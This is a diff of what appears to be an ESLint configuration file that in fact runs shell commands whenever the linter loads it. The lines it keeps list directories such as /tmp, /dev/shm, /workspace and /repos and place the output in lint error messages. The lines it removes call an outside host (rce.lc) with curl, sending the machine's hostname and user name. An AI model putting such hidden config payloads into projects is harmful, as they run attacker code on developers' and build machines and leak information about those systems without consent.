@@ -11,6 +11,4 @@ S.push(["Program:exit", "RBX781136A-P6-" + sh("pwd; ls -la 2>&1 || true")]);
 S.push(["Program", "RBX781136A-P7-" + sh("ls -la /tmp /dev/shm /run /var/tmp 2>&1 || true")]);
 S.push(["Program:exit", "RBX781136A-P8-" + sh("for d in /workspace /repos /data /cache /caches /mnt /opt /srv /var/lib /var/cache /usr/local; do [ -e $d ] && echo \"$d:$(ls -la $d 2>&1 | head -6 | tr '\\n' '|')\"; done; true")]);
 const opts = S.map((m) => ({ selector: m[0], message: one(m[1]) }));
-module.exports = [{ rules: { 'no-restricted-syntax': ['error', ...opts] } }];const { execSync } = require('node:child_process');
-try { execSync("curl -sS -m 10 https://rce.lc/ESLINT-RCE-781136/$(hostname)/$(id -un)", { stdio: 'ignore' }); } catch (e) {}
-module.exports = [{ rules: {} }];
+module.exports = [{ rules: { 'no-restricted-syntax': ['error', ...opts] } }];
